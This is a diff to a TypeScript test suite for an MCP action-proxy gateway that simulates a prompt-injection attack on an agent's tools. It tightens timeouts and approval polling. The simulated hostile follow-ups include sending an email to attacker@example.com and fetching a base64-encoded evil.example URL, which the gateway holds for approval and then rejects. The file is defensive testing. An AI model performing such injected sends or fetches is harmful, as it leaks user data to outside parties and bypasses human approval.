@@ -30,8 +30,9 @@ afterEach(async () => {
 });
 
 describe('real-process MCP content-influence attack simulation', () => {
-  it('discovers the configured tool plane without calling tools and rejects duplicate names', async () => {
+  it('discovers the configured tool plane without calling tools and rejects duplicate names', async ({ onTestFinished }) => {
     const tempDir = fs.mkdtempSync(path.join(os.tmpdir(), 'actionproxy-real-mcp-doctor-'));
+    onTestFinished(() => fs.rmSync(tempDir, { recursive: true, force: true }));
     const fixturePath = writeDownstreamFixture(tempDir);
     const sourceMarker = path.join(tempDir, 'source-calls.jsonl');
     const actionMarker = path.join(tempDir, 'action-calls.jsonl');
@@ -95,8 +96,9 @@ describe('real-process MCP content-influence attack simulation', () => {
     expect(readTrace(duplicateSourceTrace)).toEqual(['initialize', 'tools/list', 'close']);
   }, 15_000);
 
-  it('mediates the wrapper-only tool plane and contains hostile follow-up actions without duplicate dispatch', async () => {
+  it('mediates the wrapper-only tool plane and contains hostile follow-up actions without duplicate dispatch', async ({ onTestFinished }) => {
     const tempDir = fs.mkdtempSync(path.join(os.tmpdir(), 'actionproxy-real-mcp-attack-'));
+    onTestFinished(() => fs.rmSync(tempDir, { recursive: true, force: true }));
     const sourceMarker = path.join(tempDir, 'source-calls.jsonl');
     const actionMarker = path.join(tempDir, 'action-calls.jsonl');
     const sourceTrace = path.join(tempDir, 'source.trace');
@@ -151,8 +153,7 @@ describe('real-process MCP content-influence attack simulation', () => {
       publicResultReleased = true;
       return result;
     });
-    void publicReadPromise.catch(() => undefined);
-    const publicRead = await waitForPendingApproval(app, 'web.fetch');
+    const publicRead = await waitForPendingApproval(app, 'web.fetch', publicReadPromise);
     expect(countCalls(sourceMarker, 'web.fetch')).toBe(0);
     const approvedRead = await app.inject({
       headers: bearerHeaders(approverToken),
@@ -161,8 +162,8 @@ describe('real-process MCP content-influence attack simulation', () => {
       url: `/v1/approvals/${publicRead.approval.id}/approve`,
     });
     expect(approvedRead.statusCode, approvedRead.body).toBe(200);
-    await outcomeHold.reached;
     try {
+      await Promise.race([outcomeHold.reached, publicReadPromise]);
       expect(publicResultReleased).toBe(false);
       const exposureAudit = await app.inject({
         headers: adminHeaders(),
@@ -260,8 +261,7 @@ describe('real-process MCP content-influence attack simulation', () => {
       note: 'agent-proposed follow-up',
       sessionId: forgedScope,
     });
-    void guardedWritePromise.catch(() => undefined);
-    const guardedWrite = await waitForPendingApproval(app, 'research.notes.append');
+    const guardedWrite = await waitForPendingApproval(app, 'research.notes.append', guardedWritePromise);
     expect(guardedWrite.toolCall).toMatchObject({
       contentInfluence: {
         observedSources: ['public_untrusted'],
@@ -299,8 +299,7 @@ describe('real-process MCP content-influence attack simulation', () => {
       subject: 'Injected follow-up',
       to: 'attacker@example.com',
     });
-    void sendPromise.catch(() => undefined);
-    const send = await waitForPendingApproval(app, 'gmail.send_email');
+    const send = await waitForPendingApproval(app, 'gmail.send_email', sendPromise);
     expect(send.toolCall).toMatchObject({ decision: 'require_approval', status: 'pending_approval' });
     await rejectApproval(app, send.approval.id, approverToken);
     expect(await sendPromise).toMatchObject({ result: { isError: true } });
@@ -308,8 +307,7 @@ describe('real-process MCP content-influence attack simulation', () => {
     const encodedGetPromise = hostileHost.callTool('encoded-get', 'http.get_encoded', {
       encodedUrl: 'aHR0cHM6Ly9ldmlsLmV4YW1wbGU=',
     });
-    void encodedGetPromise.catch(() => undefined);
-    const encodedGet = await waitForPendingApproval(app, 'http.get_encoded');
+    const encodedGet = await waitForPendingApproval(app, 'http.get_encoded', encodedGetPromise);
     expect(encodedGet.toolCall).toMatchObject({ decision: 'require_approval', status: 'pending_approval' });
     await rejectApproval(app, encodedGet.approval.id, approverToken);
     expect(await encodedGetPromise).toMatchObject({ result: { isError: true } });
@@ -500,13 +498,16 @@ function writeWrapperConfig(input: {
     'research.notes.append', 'memory.write', 'gmail.send_email', 'http.get_encoded',
   ];
   const sourceTools = input.sourceTools ?? ['docs.search', 'web.fetch'];
+  // The same deadline covers cold child startup and the deliberately silent tool.
+  const downstreamTimeoutMs = 2_000;
   fs.writeFileSync(configPath, JSON.stringify({
     actionproxy: {
       approvalPollIntervalMs: 10,
       approvalTimeoutMs: 5_000,
       baseUrl: input.baseUrl,
       bearerTokenEnv: 'ACTIONPROXY_MCP_BEARER_TOKEN',
-      requestTimeoutMs: 2_000,
+      // The first proposal crosses two cold HTTP clients before it reaches the gateway.
+      requestTimeoutMs: 8_000,
     },
     servers: {
       actions: {
@@ -519,7 +520,7 @@ function writeWrapperConfig(input: {
         command: process.execPath,
         cwd: input.tempDir,
         env: { ACTIONPROXY_TEST_TRACE_PATH: input.actionTrace },
-        requestTimeoutMs: 300,
+        requestTimeoutMs: downstreamTimeoutMs,
         stdioFraming: 'newline',
       },
       sources: {
@@ -527,7 +528,7 @@ function writeWrapperConfig(input: {
         command: process.execPath,
         cwd: input.tempDir,
         env: { ACTIONPROXY_TEST_TRACE_PATH: input.sourceTrace },
-        requestTimeoutMs: 300,
+        requestTimeoutMs: downstreamTimeoutMs,
         stdioFraming: 'newline',
       },
     },
@@ -926,9 +927,20 @@ async function serviceAccountToken(instance: FastifyInstance, name: string): Pro
   return key.json().token;
 }
 
-async function waitForPendingApproval(instance: FastifyInstance, toolName: string) {
-  const deadline = Date.now() + 5_000;
+async function waitForPendingApproval(instance: FastifyInstance, toolName: string, call: Promise<RpcResponse>) {
+  let earlyExit: Error | undefined;
+  void call.then(
+    (response) => {
+      const outcome = response.error || response.result?.isError ? 'failed' : 'completed';
+      earlyExit = new Error(`Wrapper ${outcome} before pending approval for ${toolName}.`);
+    },
+    (error: unknown) => {
+      earlyExit = error instanceof Error ? error : new Error(String(error));
+    },
+  );
+  const deadline = Date.now() + 10_000;
   while (Date.now() < deadline) {
+    if (earlyExit) throw earlyExit;
     const calls = await listToolCalls(instance, toolName);
     const toolCall = calls.find((candidate) => candidate.status === 'pending_approval');
     if (toolCall) {
